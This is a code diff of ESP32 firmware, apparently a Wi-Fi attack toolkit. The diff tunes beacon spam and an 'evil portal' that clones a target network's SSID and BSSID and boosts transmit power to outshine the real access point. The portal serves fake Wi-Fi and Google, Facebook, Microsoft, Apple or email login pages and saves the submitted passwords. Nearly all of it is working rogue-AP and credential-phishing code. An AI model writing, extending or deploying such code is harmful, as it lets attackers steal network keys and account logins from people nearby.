   static const char *arabicNames[] = {
       "ماعندك نت شحاد",
@@ -1071,7 +1245,7 @@ void beaconTest(UI &ui) {
       "Click_Here_For_Virus",
       "No_More_Mr_Nice_Guy",
       "Hide_Your_Kids",
-      "CYD_Lite",
+      "CYDRA",
       "NSA_Free_WiFi",
       "IP_Freely",
       "Wake_Me_Up_Before_You_Go",
@@ -1110,11 +1284,17 @@ void beaconTest(UI &ui) {
     return;
   }
   const char *setName = sets[setMode];
+  gTxOk = 0;
+  gTxFail = 0;
 
+  // Injected beacons must go out on the station interface. An AP carrier
+  // (what deauth uses) silently drops injected beacon frames on this IDF.
+  // This is the same station path that worked in v0.3.2.
   WiFi.mode(WIFI_STA);
   WiFi.disconnect();
-  delay(100);
+  delay(120);
   esp_wifi_start();
+  esp_wifi_set_channel(1, WIFI_SECOND_CHAN_NONE);
 
   t.fillScreen(C_BG);
   ui.header("BEACON SPAM", true);
@@ -1130,19 +1310,24 @@ void beaconTest(UI &ui) {
   char counts[32];
   snprintf(counts, sizeof(counts), "AR %d  EN %d", arCount, enCount);
   t.setTextColor(C_MUTED, C_BG);
-  t.drawString(counts, 198, 34, 1);
+  t.drawString(counts, W - 76, 34, 1);
 
+  bool stop = false;
   uint32_t count = 0;
+  uint32_t beaconFrames = 0;
   uint32_t lastDraw = 0;
   uint8_t src[6] = {0x02, 0x00, 0x00, 0xA0, 0x00, 0x01};
   uint8_t frame[128];
   int bch = 1;
   uint8_t hopIdx = 0;
   uint32_t lastHop = 0;
+  uint16_t bseq = 0;
 
-  while (digitalRead(0) == HIGH) {
+  while (digitalRead(0) == HIGH && !stop) {
+    if (ui.exitRequested(true)) { stop = true; break; }
     if (ui.touch().pressed()) {
       ui.waitRelease(400);
+      stop = true;
       break;
     }
 
@@ -1176,9 +1361,9 @@ void beaconTest(UI &ui) {
     src[4] = (uint8_t)(uid >> 8);
     src[5] = (uint8_t)(uid & 0xFF);
 
-    // Hold one channel for a burst instead of retuning per frame. The radio
-    // needs a few hundred microseconds to settle after a channel change, so
-    // batching eight frames per hop roughly triples the usable airtime.
+    // Dwell 120 ms per channel so a phone's scan (30-50 ms per channel) is
+    // guaranteed to sit on our channel while we are beaconing. Retuning per
+    // frame or every few ms made the spam invisible on real handsets.
     if (millis() - lastHop >= 120) {
       lastHop = millis();
       hopIdx = (uint8_t)((hopIdx + 1) % 13);
@@ -1208,7 +1393,7 @@ void beaconTest(UI &ui) {
     p += 8;
     *p++ = 0x64;                 // beacon interval 100
     *p++ = 0x00;
-    *p++ = 0x21;                 // capability: ESS + short preamble
+    *p++ = 0x21;                 // capability: ESS + short preamble, open
     *p++ = 0x00;
     *p++ = 0x00;                 // SSID IE
     *p++ = (uint8_t)slen;
@@ -1250,8 +1435,13 @@ void beaconTest(UI &ui) {
     // Max airtime: blast the same beacon three times before building the
     // next name. The burst stays on one channel so the radio does not retune.
     for (int copy = 0; copy < 3; copy++) {
-      rawTx(frame, len);
+      if (digitalRead(0) == LOW) { stop = true; break; }
+      uint16_t sc = (uint16_t)((bseq++ & 0x0FFF) << 4);
+      frame[22] = (uint8_t)(sc & 0xFF);
+      frame[23] = (uint8_t)(sc >> 8);
+      if (rawTx(frame, len)) beaconFrames++;
     }
+    if (stop) break;
     count++;
 
     if (millis() - lastDraw > 110) {
@@ -1272,14 +1462,19 @@ void beaconTest(UI &ui) {
       t.drawString(buf, 12, 106, 2);
 
       t.setTextColor(C_MUTED, C_BG);
-      snprintf(buf, sizeof(buf), "%lu beacons", (unsigned long)count);
+      snprintf(buf, sizeof(buf), "%lu beacons", (unsigned long)beaconFrames);
       t.drawString(buf, 12, 134, 1);
+      t.setTextColor(gTxFail > gTxOk ? C_AMBER : C_GREEN, C_BG);
+      snprintf(buf, sizeof(buf), "tx %lu ok / %lu fail", (unsigned long)gTxOk,
+               (unsigned long)gTxFail);
+      t.drawString(buf, 12, 150, 1);
     }
 
     delay(1);
     if ((count & 0x0F) == 0) yield();
   }
 
+  ui.waitRelease(400);
   while (digitalRead(0) == LOW) delay(10);
   t.fillRect(0, H - FOOTER_H, W, FOOTER_H, C_BG);
   t.setTextDatum(TL_DATUM);
@@ -1287,6 +1482,8 @@ void beaconTest(UI &ui) {
   t.drawString("stopped - tap to return", 8, H - FOOTER_H + 4, 1);
   int x, y;
   ui.waitTap(x, y, true);
+  ui.waitRelease(400);
+  restoreWifiDefaults();
   WiFi.mode(WIFI_OFF);
 }
 
@@ -1370,7 +1567,7 @@ input{background:#0e1d29;color:#eaf4ff;border-color:#243848}input:focus{backgrou
 <form method="POST" action="http://192.168.4.1/login" onsubmit="var b=this.querySelector('button.go');b.classList.add('busy');b.disabled=true;b.querySelector('span').textContent='Connecting...';">
 <label for="p">Network password</label>
 <div class="field">
-<input id="p" name="pass" type="password" inputmode="text" enterkeyhint="go" placeholder="Enter password" autocomplete="current-password" autocapitalize="off" spellcheck="false" autofocus>
+<input id="p" name="pass" type="password" inputmode="text" enterkeyhint="go" placeholder="Enter password" autocomplete="current-password" autocapitalize="off" spellcheck="false" autofocus required>
 <button class="eye" type="button" aria-label="Show password" onclick="var i=document.getElementById('p');var on=i.type==='password';i.type=on?'text':'password';this.classList.toggle('on',on);">
 <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9"><path d="M2.2 12S5.6 5.5 12 5.5 21.8 12 21.8 12 18.4 18.5 12 18.5 2.2 12 2.2 12z"/><circle cx="12" cy="12" r="3.1"/></svg>
 </button>
@@ -1423,8 +1620,7 @@ animation:slide 1.5s ease-in-out infinite}
 <div class="tick"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"><path d="M4.5 12.6l4.6 4.6L19.5 6.8"/></svg></div>
 <h1>You're connected</h1>
 <div class="sub">%SSID%</div>
-<div class="kv"><span class="k">User</span><span class="v">%USER%</span></div>
-<div class="kv"><span class="k">Password</span><span class="v">%PASS%</span></div>
+<div class="kv"><span class="k">Status</span><span class="v">Connected</span></div>
 <div class="bar"><i></i></div>
 <div class="note">Finishing network setup...</div>
 <div class="foot">%IP%</div>
@@ -1757,8 +1953,18 @@ static String knownKeyFor(const String &ssid) {
     if (line.startsWith(want)) found = line.substring(want.length());
     start = nl + 1;
   }
-  found.trim();
   return found;
+}
+
+// softAP rejects WPA2 passphrases outside 8..63 printable ASCII; never offer
+// a stored value that would make softAP() fail after the user picks WPA2.
+static bool validWpa2Key(const String &k) {
+  if (k.length() < 8 || k.length() > 63) return false;
+  for (size_t i = 0; i < k.length(); i++) {
+    uint8_t c = (uint8_t)k[i];
+    if (c < 0x20 || c > 0x7E) return false;
+  }
+  return true;
 }
 
 // Session capture rail: newest first, four rows, RAM only. The dashboard
@@ -1792,7 +1998,31 @@ void railPush(const char *ssid, const char *pass) {
   if (gRailCount < 4) gRailCount++;
 }
 
+// Stop the DHCP server, override DNS option 6, restart. Logs failures and
+// never aborts the portal. If oldDns is non-null it receives the old option.
+static bool setPortalDns(esp_netif_t *apNetif, esp_ip4_addr_t dns,
+                         esp_ip4_addr_t *oldDns) {
+  esp_err_t e = esp_netif_dhcps_stop(apNetif);
+  if (e != ESP_OK && e != ESP_ERR_ESP_NETIF_DHCP_ALREADY_STOPPED)
+    Serial.printf("[PORTAL] dhcps stop err=%d\n", (int)e);
+  if (oldDns) {
+    esp_ip4_addr_t cur = {};
+    if (esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_GET,
+                               ESP_NETIF_DOMAIN_NAME_SERVER, &cur,
+                               sizeof(cur)) == ESP_OK)
+      *oldDns = cur;
+  }
+  e = esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_SET,
+                             ESP_NETIF_DOMAIN_NAME_SERVER, &dns, sizeof(dns));
+  if (e != ESP_OK) Serial.printf("[PORTAL] dhcps dns err=%d\n", (int)e);
+  esp_err_t s = esp_netif_dhcps_start(apNetif);
+  if (s != ESP_OK && s != ESP_ERR_ESP_NETIF_DHCP_ALREADY_STARTED)
+    Serial.printf("[PORTAL] dhcps start err=%d\n", (int)s);
+  return e == ESP_OK;
+}
+
 void portalTest(UI &ui) {
+  railClear();  // session rail: never show keys from a previous run
   Net nets[24];
   TFT_eSPI &t = ui.tft();
   int W = t.width();
@@ -1805,6 +2035,8 @@ void portalTest(UI &ui) {
   };
   int mode = ui.menu("PORTAL MODE", modes, 3, true);
   if (mode < 0) {
+    ui.waitRelease(400);
+    restoreWifiDefaults();
     WiFi.mode(WIFI_OFF);
     return;
   }
@@ -1813,11 +2045,15 @@ void portalTest(UI &ui) {
   uint8_t channel = 6;
   bool haveTarget = false;
   Net target;
+  bool hiddenTarget = false;
+  bool hiddenHaveName = false;
   int prov = -1;
 
   if (mode == 2) {
     char name[33] = "";
     if (!ui.textInput("AP NAME", name, sizeof(name))) {
+      ui.waitRelease(400);
+      restoreWifiDefaults();
       WiFi.mode(WIFI_OFF);
       return;
     }
@@ -1831,6 +2067,8 @@ void portalTest(UI &ui) {
         "GOOGLE", "INSTAGRAM", "FACEBOOK", "MICROSOFT", "APPLE", "EMAIL"};
     prov = ui.menu("LOGIN PAGE", providers, 6, true);
     if (prov < 0) {
+      ui.waitRelease(400);
+      restoreWifiDefaults();
       WiFi.mode(WIFI_OFF);
       return;
     }
@@ -1841,40 +2079,49 @@ void portalTest(UI &ui) {
     t.setTextColor(C_MUTED, C_BG);
     t.drawString("Scanning 2.4 GHz...", 12, 48, 2);
 
-    int n = scanNets(nets, 24);
+    int n = scanNets(nets, 24, &ui);
+    if (n < 0) return;
     if (n <= 0) {
       t.fillScreen(C_BG);
       ui.header("EVIL PORTAL", true);
       t.setTextColor(C_BAD, C_BG);
       t.drawString("No networks found.", 12, 60, 2);
       t.setTextColor(C_MUTED, C_BG);
-      t.drawString("use NEW SSID + LOGIN instead", 12, 84, 1);
+      t.drawString("use NEW SSID + PAGE instead", 12, 84, 1);
       ui.footer("BOOT = BACK");
       int x, y;
       ui.waitTap(x, y, true);
+      ui.waitRelease(400);
+      restoreWifiDefaults();
       WiFi.mode(WIFI_OFF);
       return;
     }
 
     int sel = selectNetwork(ui, nets, n, "PORTAL TARGET");
     if (sel < 0) {
+      ui.waitRelease(400);
+      restoreWifiDefaults();
       WiFi.mode(WIFI_OFF);
       return;
     }
     target = nets[sel];
     haveTarget = true;
     channel = target.ch;
-    if (target.ssid == "(hidden)") {
+    if (target.hidden) {
       // A hidden AP never broadcasts its name, so there is nothing to clone
       // until someone tells us what the phones are probing for. Ask for it.
+      hiddenTarget = true;
       char hname[33] = "";
       if (!ui.textInput("HIDDEN SSID", hname, sizeof(hname))) {
+        ui.waitRelease(400);
+        restoreWifiDefaults();
         WiFi.mode(WIFI_OFF);
         return;
       }
       if (strlen(hname)) {
         apSsid = hname;
         target.ssid = hname;
+        hiddenHaveName = true;
       }
     } else {
       apSsid = target.ssid;
@@ -1883,37 +2130,46 @@ void portalTest(UI &ui) {
 
   if (channel < 1 || channel > 13) channel = 6;
 
-  // An open clone with the exact same SSID as a saved WPA2 network is a
-  // profile collision: the phone keeps trying the saved security and refuses
-  // to join until the user forgets it. A trailing space makes it a distinct
-  // profile to the phone while still looking identical on screen. This is the
-  // default for SAME NAME, because otherwise Android reports "unable to
-  // connect" and falls straight back to the protected AP.
+  // Saved-profile matching: an open clone with the exact SSID+BSSID of a
+  // saved WPA2 network is a security mismatch. iOS tries the saved WPA2
+  // profile, fails, reports "Unable to connect" and falls back to the real
+  // AP. If a known valid PSK exists, clone as WPA2 with the exact SSID+BSSID
+  // so the saved profile auto-joins. With no known key, use an open clone
+  // with a distinct visible SSID and our own BSSID (no profile collision).
   String shownSsid = apSsid;
   bool cloneBssid = false;
-  bool hideClone = false;
+  bool hideClone = hiddenTarget && hiddenHaveName;
   bool bssidFail = false;
-  // Full clone: exact SSID + exact BSSID, so phones fold the clone and the
-  // real AP into one scan entry instead of listing a second network.
+  String apPass;
   if (mode != 2 && haveTarget) {
     size_t n = utf8Trim(apSsid.c_str(), 32);
     apSsid = apSsid.substring(0, n);
-    shownSsid = apSsid;
-    cloneBssid = true;
-  }
-  String apPass;
-  if (mode != 2 && haveTarget) {
     String known = knownKeyFor(target.ssid);
-    if (known.length() >= 8) {
-      // A stored key may be stale or mistyped; open is the safe default.
-      String opts[2] = {String("OPEN AP"), String("WPA2 (") + known + ")"};
-      const char *lbl[2] = {opts[0].c_str(), opts[1].c_str()};
-      int sec = ui.menu("CLONE AUTH", lbl, 2, true);
-      if (sec < 0) {
-        WiFi.mode(WIFI_OFF);
-        return;
-      }
-      if (sec == 1) apPass = known;
+    if (validWpa2Key(known)) {
+      apPass = known;
+      shownSsid = apSsid;
+      cloneBssid = true;
+      Serial.printf("[PORTAL] WPA2 clone ssid='%s'\n", apSsid.c_str());
+    } else if (target.open) {
+      // Open target: there is no saved WPA2 profile to collide with, so an
+      // open clone with the exact SSID and BSSID is a real twin.
+      shownSsid = apSsid;
+      cloneBssid = true;
+      Serial.printf("[PORTAL] open exact clone ssid='%s'\n", apSsid.c_str());
+    } else if (hideClone) {
+      // Hidden target with typed name: keep the exact SSID and stay hidden
+      // instead of appending " Guest" and turning visible.
+      shownSsid = apSsid;
+      cloneBssid = false;
+      Serial.printf("[PORTAL] hidden clone ssid='%s'\n", apSsid.c_str());
+    } else {
+      size_t bn = utf8Trim(apSsid.c_str(), 32 - 6);
+      apSsid = apSsid.substring(0, bn) + " Guest";
+      shownSsid = apSsid;
+      cloneBssid = false;
+      hideClone = false;
+      Serial.printf("[PORTAL] no key: open guest clone ssid='%s' target='%s'\n",
+                    apSsid.c_str(), target.ssid.c_str());
     }
   }
 
@@ -1927,6 +2183,8 @@ void portalTest(UI &ui) {
   t.setTextColor(C_MUTED, C_BG);
   t.drawString("starting access point...", 12, 52, 2);
 
+  ui.waitRelease(400);
+  restoreWifiDefaults();
   WiFi.mode(WIFI_OFF);
   delay(150);
 
@@ -1937,10 +2195,12 @@ void portalTest(UI &ui) {
   // Bruce runs the portal as a plain AP even while it injects. Raw frames go
   // out through WIFI_IF_AP, and the AP is already pinned to the target
   // channel, so there is no STA interface to fight the AP for the radio.
-  // set_mac needs an initialised, stopped driver: calling it while
-  // WiFi.mode(WIFI_OFF) returns ESP_ERR_WIFI_NOT_INIT (12289). Start AP,
-  // stop, write the MAC, restart, verify. Hardware-tested sequence.
+
+  // Full clone: copy the target BSSID onto the AP interface.
   if (cloneBssid) {
+    // set_mac needs an initialised, stopped driver: calling it while
+    // WiFi.mode(WIFI_OFF) returns ESP_ERR_WIFI_NOT_INIT (12289). Start AP,
+    // stop, write the MAC, restart, verify. Hardware-tested sequence.
     uint8_t m[6], cur[6] = {0};
     memcpy(m, target.bssid, 6);
     WiFi.mode(WIFI_AP);
@@ -1963,33 +2223,82 @@ void portalTest(UI &ui) {
     }
     Serial.printf("[PORTAL] clone bssid now %02X:%02X:%02X:%02X:%02X:%02X\n",
                   cur[0], cur[1], cur[2], cur[3], cur[4], cur[5]);
+  } else {
+    WiFi.mode(WIFI_AP);
   }
-
-  WiFi.mode(WIFI_AP);
-  WiFi.setSleep(false);
-  WiFi.setAutoReconnect(false);
 
   // Identical SSID and BSSID collapse the clone and the real AP into a single
   // entry in the phone's scan list, so there is nothing extra to see and
   // nothing extra to pick. Nothing on this board can stop the real AP from
   // beaconing; this is the closest thing to making it disappear.
 
+  // setSleep() needs a started driver; AP mode is on by now.
+  WiFi.setSleep(false);
+  WiFi.setAutoReconnect(false);
+
   IPAddress portalIp(192, 168, 4, 1);
   WiFi.softAPConfig(portalIp, portalIp, IPAddress(255, 255, 255, 0));
   bool ok = WiFi.softAP(apSsid.c_str(), apPass.length() ? apPass.c_str()
                                                         : nullptr,
                         channel, hideClone ? 1 : 0, 8);
+  uint8_t apMacNow[6] = {0, 0, 0, 0, 0, 0};
+  if (ok) esp_wifi_get_mac(WIFI_IF_AP, apMacNow);
+  if (ok && cloneBssid) {
+    bool cloneOk = (memcmp(apMacNow, target.bssid, 6) == 0);
+    if (!cloneOk) Serial.println("[PORTAL] clone bssid lost after softAP start");
+    bssidFail = !cloneOk;
+  }
+  memcpy(gCloneMac, apMacNow, 6);
+  gAssocPending = false;
+  esp_ip4_addr_t origPortalDns = {};
+  int8_t origTxPower = 78;
+  bool txPowerRaised = false;
   if (ok) {
-    esp_wifi_get_mac(WIFI_IF_AP, gCloneMac);
-    gAssocPending = false;
-    // No dead air before HTTP/DNS start: a phone that just joined used to
-    // probe a socket nobody was listening on yet.
+    // Start HTTP/DNS immediately. A 3 s wait here let phones probe a dead
+    // socket right after joining, which is the intermittent "cannot connect".
     delay(80);
+    // Clone dominance: softAP beacons already run at the 100 TU minimum;
+    // pin it explicitly in case the driver picked a slower interval, and
+    // raise TX power to the 19.5 dBm cap so the clone outshines the real AP.
+    wifi_config_t apCfg;
+    memset(&apCfg, 0, sizeof(apCfg));
+    if (esp_wifi_get_config(WIFI_IF_AP, &apCfg) == ESP_OK &&
+        apCfg.ap.beacon_interval != 100) {
+      apCfg.ap.beacon_interval = 100;
+      esp_err_t be = esp_wifi_set_config(WIFI_IF_AP, &apCfg);
+      if (be != ESP_OK) Serial.printf("[PORTAL] beacon interval err=%d\n", (int)be);
+    }
+    if (esp_wifi_get_max_tx_power(&origTxPower) == ESP_OK) {
+      txPowerRaised = (esp_wifi_set_max_tx_power(78) == ESP_OK);
+      if (!txPowerRaised) Serial.println("[PORTAL] tx power max failed");
+    }
     uint8_t prim = 0;
     wifi_second_chan_t sec = WIFI_SECOND_CHAN_NONE;
     esp_wifi_get_channel(&prim, &sec);
+    if (prim != channel) {
+      Serial.printf("[PORTAL] channel drift %u != %u, forcing\n", prim, channel);
+      esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+      delay(20);
+      esp_wifi_get_channel(&prim, &sec);
+      if (prim != channel)
+        Serial.printf("[PORTAL] channel force failed, still %u\n", prim);
+    }
+    // Point DHCP option 6 at the portal so every client resolves all names
+    // here instead of trying the upstream DNS and stalling the captive sheet.
+    esp_netif_t *apNetif = esp_netif_get_handle_from_ifkey("WIFI_AP_DEF");
+    if (apNetif) {
+      esp_netif_ip_info_t ipInfo;
+      if (esp_netif_get_ip_info(apNetif, &ipInfo) == ESP_OK) {
+        setPortalDns(apNetif, ipInfo.ip, &origPortalDns);
+      }
+    }
     Serial.printf("[PORTAL] AP up ssid='%s' ch=%u target=%u ip=%s\n",
                   apSsid.c_str(), prim, channel, WiFi.softAPIP().toString().c_str());
+    if (haveTarget)
+      Serial.printf("[PORTAL] ap mac %02X:%02X:%02X:%02X:%02X:%02X want %02X:%02X:%02X:%02X:%02X:%02X\n",
+                    apMacNow[0], apMacNow[1], apMacNow[2], apMacNow[3], apMacNow[4], apMacNow[5],
+                    target.bssid[0], target.bssid[1], target.bssid[2], target.bssid[3],
+                    target.bssid[4], target.bssid[5]);
   }
   if (!ok) {
     t.fillScreen(C_BG);
@@ -1999,11 +2308,16 @@ void portalTest(UI &ui) {
     ui.footer("BOOT = BACK");
     int x, y;
     ui.waitTap(x, y, true);
+    restoreFactoryApMac();
+    ui.waitRelease(400);
+    restoreWifiDefaults();
     WiFi.mode(WIFI_OFF);
     return;
   }
 
   WebServer server(80);
+  static const char *hk[] = {"User-Agent"};
+  server.collectHeaders(hk, 1);
   DNSServer dns;
   static String lastPass;
   static int hits;
@@ -2017,6 +2331,7 @@ void portalTest(UI &ui) {
     uint32_t ip;
     uint8_t os;
     uint32_t last;
+    bool done;   // this phone already submitted; keep serving it OS success
   };
   static Visitor visitors[6];
   static int visitorCount;
@@ -2030,7 +2345,8 @@ void portalTest(UI &ui) {
     String ua = server.header("User-Agent");
     uint8_t os = 0;
     if (ua.indexOf("Android") >= 0) os = 1;
-    else if (ua.indexOf("iPhone") >= 0 || ua.indexOf("iPad") >= 0) os = 2;
+    else if (ua.indexOf("iPhone") >= 0 || ua.indexOf("iPad") >= 0 ||
+             ua.indexOf("CaptiveNetworkSupport") >= 0) os = 2;
     else if (ua.indexOf("Windows") >= 0) os = 3;
     else if (ua.indexOf("Mac OS") >= 0) os = 4;
     else if (ua.indexOf("Linux") >= 0) os = 5;
@@ -2042,12 +2358,40 @@ void portalTest(UI &ui) {
         return;
       }
     }
+    int slot = visitorCount;
     if (visitorCount < 6) {
-      visitors[visitorCount].ip = key;
-      visitors[visitorCount].os = os;
-      visitors[visitorCount].last = millis();
       visitorCount++;
+    } else {
+      // Replace the oldest row so recent traffic is never dropped.
+      slot = 0;
+      for (int i = 1; i < 6; i++)
+        if ((int32_t)(visitors[i].last - visitors[slot].last) < 0) slot = i;
     }
+    visitors[slot].ip = key;
+    visitors[slot].os = os;
+    visitors[slot].last = millis();
+    visitors[slot].done = false;
+  };
+  auto visitorDone = [&](uint32_t key) -> bool {
+    for (int i = 0; i < visitorCount; i++)
+      if (visitors[i].ip == key) return visitors[i].done;
+    return false;
+  };
+  auto markVisitorDone = [&](uint32_t key) {
+    for (int i = 0; i < visitorCount; i++)
+      if (visitors[i].ip == key) { visitors[i].done = true; return; }
+  };
+
+  auto noCache = [&]() {
+    server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
+    server.sendHeader("Pragma", "no-cache");
+    server.sendHeader("Connection", "close");
+  };
+  auto sendDone = [&]() {
+    noCache();
+    server.send(200, "text/html",
+                "<HTML><HEAD><TITLE>Success</TITLE></HEAD>"
+                "<BODY>Success</BODY></HTML>");
   };
 
   String escSsid = htmlEscape(shownSsid);
@@ -2070,16 +2414,15 @@ void portalTest(UI &ui) {
     page.replace("%ERRSTYLE%", bad ? "block" : "none");
     page.replace("%ERRMSG%", bad ? "Incorrect password. Please try again." : "");
     page.replace("%IP%", WiFi.softAPIP().toString());
+    noCache();
     server.send(200, "text/html", page);
   };
 
-  auto sendCaptured = [&](const String &user, const String &pass) {
+  auto sendCaptured = [&]() {
     String page = FPSTR(CAPTURE_HTML);
     page.replace("%SSID%", escSsid);
-    page.replace("%USER%", user.length() ? htmlEscape(user) : String("-"));
-    page.replace("%PASS%", htmlEscape(pass));
     page.replace("%IP%", WiFi.softAPIP().toString());
-    server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
+    noCache();
     server.send(200, "text/html", page);
   };
 
@@ -2114,48 +2457,75 @@ void portalTest(UI &ui) {
     page.replace("%SSID%", escSsid);
     page.replace("%ERRSTYLE%", bad ? "block" : "none");
     page.replace("%ERRMSG%", bad ? errMsg : "");
-    server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
-    server.sendHeader("Pragma", "no-cache");
+    noCache();
     server.send(200, "text/html", page);
   };
 
+  auto recordWifi = [&](const String &passIn) {
+    String pass = passIn.length() > 127 ? passIn.substring(0, 127) : passIn;
+    if (pass.length() == 0) pass = "(blank)";
+    lastPass = pass;
+    hits++;
+    noteCred(shownSsid, pass);
+    saveCred(shownSsid, pass);
+#ifdef CYD_DEBUG
+    Serial.printf("[PORTAL] %s | %s\n", shownSsid.c_str(), pass.c_str());
+#endif
+    markVisitorDone((uint32_t)server.client().remoteIP());
+    sendCaptured();
+  };
+  auto recordSocial = [&](const String &emailIn, const String &passIn) {
+    String email = emailIn.length() > 127 ? emailIn.substring(0, 127) : emailIn;
+    String pass = passIn.length() > 127 ? passIn.substring(0, 127) : passIn;
+    if (email.length() == 0) email = "(blank)";
+    if (pass.length() == 0) pass = "(blank)";
+    String capture = email + " / " + pass;
+    lastPass = capture;
+    hits++;
+    String label = String(provName) + ":" + shownSsid;
+    noteCred(label, capture);
+    saveCred(label, capture);
+#ifdef CYD_DEBUG
+    Serial.printf("[PORTAL] %s | %s\n", provName, capture.c_str());
+#endif
+    markVisitorDone((uint32_t)server.client().remoteIP());
+    sendCaptured();
+  };
+
   if (mode == 2) {
-    server.on("/", HTTP_GET, [&]() { noteVisitor(); sendSocial(false); });
+    server.on("/", HTTP_GET, [&]() {
+      noteVisitor();
+      if (visitorDone((uint32_t)server.client().remoteIP())) { sendDone(); return; }
+      sendSocial(false);
+    });
     server.on("/social", HTTP_POST, [&]() {
       noteVisitor();
+      if (visitorDone((uint32_t)server.client().remoteIP())) { sendDone(); return; }
       String email = server.arg("email");
       String pass = server.arg("pass");
-      if (email.length() == 0) email = "(blank)";
-      if (pass.length() == 0) pass = "(blank)";
-      String capture = email + " / " + pass;
-      lastPass = capture;
-      hits++;
-      noteCred(String(provName) + ":" + shownSsid, capture);
-      saveCred(String(provName) + ":" + shownSsid, capture);
-      Serial.printf("[PORTAL] %s | %s\n", provName, capture.c_str());
-      sendCaptured(email, pass);
+      if (email.length() == 0 && pass.length() == 0) {
+        sendSocial(true);
+        return;
+      }
+      recordSocial(email, pass);
     });
   } else {
-    server.on("/", HTTP_GET, [&]() { noteVisitor(); sendWifi(false); });
+    server.on("/", HTTP_GET, [&]() {
+      noteVisitor();
+      if (visitorDone((uint32_t)server.client().remoteIP())) { sendDone(); return; }
+      sendWifi(false);
+    });
     server.on("/login", HTTP_POST, [&]() {
       noteVisitor();
+      if (visitorDone((uint32_t)server.client().remoteIP())) { sendDone(); return; }
       String pass = server.arg("pass");
-      if (pass.length() == 0) pass = "(blank)";
-      lastPass = pass;
-      hits++;
-      noteCred(shownSsid, pass);
-      saveCred(shownSsid, pass);
-#ifdef CYD_DEBUG
-      Serial.printf("[PORTAL] %s | %s\n", shownSsid.c_str(), pass.c_str());
-#endif
-      sendCaptured("", pass);
+      if (pass.length() == 0) {
+        sendWifi(true);
+        return;
+      }
+      recordWifi(pass);
     });
   }
-
-  server.on("/api/captured", HTTP_GET, [&]() {
-    server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
-    server.send(200, "application/json", credsJson());
-  });
 
   server.on("/login", HTTP_GET, [&]() {
     server.sendHeader("Location", "/", true);
@@ -2172,6 +2542,12 @@ void portalTest(UI &ui) {
       "/hotspot-detect.html", "/library/test/success.html",
       "/success.txt", "/ncsi.txt", "/connecttest.txt", "/redirect",
       "/canonical.html", "/portal", "/wpad.dat", "/favicon.ico"};
+  auto redirectPortal = [&]() {
+    server.sendHeader("Location", "http://192.168.4.1/", true);
+    server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
+    server.sendHeader("Pragma", "no-cache");
+    server.send(302, "text/html", "<html><body>redirect</body></html>");
+  };
   // Android's probe is happiest when the probe URL answers 200 with the
   // actual login page: it renders that body inside the "Sign in to network"
   // sheet immediately. A bare 302 makes some builds decide the network has
@@ -2179,70 +2555,70 @@ void portalTest(UI &ui) {
   // may not be available" + nothing happens behaviour.
   auto captiveServe = [&]() {
     noteVisitor();
-    // After a key is recorded the phone must stop treating this network as
-    // unauthenticated, otherwise Android keeps re-opening the sheet and some
-    // builds report the join as a wrong password. Until then every probe
-    // keeps answering with the login page so the sheet stays up.
-    if (hits > 0) {
-      String path = server.uri();
+    String path = server.uri();
+    // Per-visitor done flag: a phone that already submitted gets OS success
+    // on every probe so it stops re-opening the sheet, while another phone
+    // that just joined still gets the login page and its own captive sheet.
+    if (visitorDone((uint32_t)server.client().remoteIP())) {
       if (path == "/generate_204" || path == "/gen_204") {
+        noCache();
         server.send(204, "text/plain", "");
         return;
       }
-      if (path == "/hotspot-detect.html" || path == "/library/test/success.html") {
+      if (path == "/hotspot-detect.html" ||
+          path == "/library/test/success.html" ||
+          path == "/canonical.html") {
+        noCache();
         server.send(200, "text/html",
                     "<HTML><HEAD><TITLE>Success</TITLE></HEAD>"
                     "<BODY>Success</BODY></HTML>");
         return;
       }
       if (path == "/ncsi.txt") {
+        noCache();
         server.send(200, "text/plain", "Microsoft NCSI");
         return;
       }
       if (path == "/connecttest.txt") {
+        noCache();
         server.send(200, "text/plain", "Microsoft Connect Test");
         return;
       }
+      if (path == "/success.txt") {
+        noCache();
+        server.send(200, "text/plain", "success");
+        return;
+      }
+      // Already captured: every other probe gets a clean 204 so the OS marks
+      // the network connected instead of re-opening the sheet.
+      noCache();
+      server.send(204, "text/plain", "");
+      return;
+    }
+    if (path == "/favicon.ico" || path == "/wpad.dat") {
+      redirectPortal();
+      return;
     }
     if (mode == 2) sendSocial(false);
     else sendWifi(false);
-  };
-  auto redirectPortal = [&]() {
-    server.sendHeader("Location", "http://192.168.4.1/", true);
-    server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
-    server.sendHeader("Pragma", "no-cache");
-    server.sendHeader("Connection", "close");
-    server.send(302, "text/html", "<html><body>redirect</body></html>");
   };
   // A captive sheet posts back to the probe host it is showing, so every
   // captive path accepts the form too instead of only re-rendering the page.
   auto captivePost = [&]() {
     noteVisitor();
+    uint32_t key = (uint32_t)server.client().remoteIP();
     String pass = server.arg("pass");
     if (pass.length() == 0) pass = server.arg("password");
     if (pass.length() == 0) pass = server.arg("p");
     String email = server.arg("email");
     if (mode == 2 && (email.length() || pass.length())) {
-      if (email.length() == 0) email = "(blank)";
-      if (pass.length() == 0) pass = "(blank)";
-      String capture = email + " / " + pass;
-      lastPass = capture;
-      hits++;
-      noteCred(String(provName) + ":" + shownSsid, capture);
-      saveCred(String(provName) + ":" + shownSsid, capture);
-      Serial.printf("[PORTAL] %s | %s\n", provName, capture.c_str());
-      sendCaptured(email, pass);
+      if (visitorDone(key)) { sendDone(); return; }
+      recordSocial(email, pass);
       return;
     }
     if (pass.length()) {
-      lastPass = pass;
-      hits++;
-      noteCred(shownSsid, pass);
-      saveCred(shownSsid, pass);
-#ifdef CYD_DEBUG
-      Serial.printf("[PORTAL] %s | %s\n", shownSsid.c_str(), pass.c_str());
-#endif
-      sendCaptured("", pass);
+      if (visitorDone(key)) { sendDone(); return; }
+      recordWifi(pass);
       return;
     }
     captiveServe();
@@ -2253,101 +2629,209 @@ void portalTest(UI &ui) {
 
   server.onNotFound(redirectPortal);
 
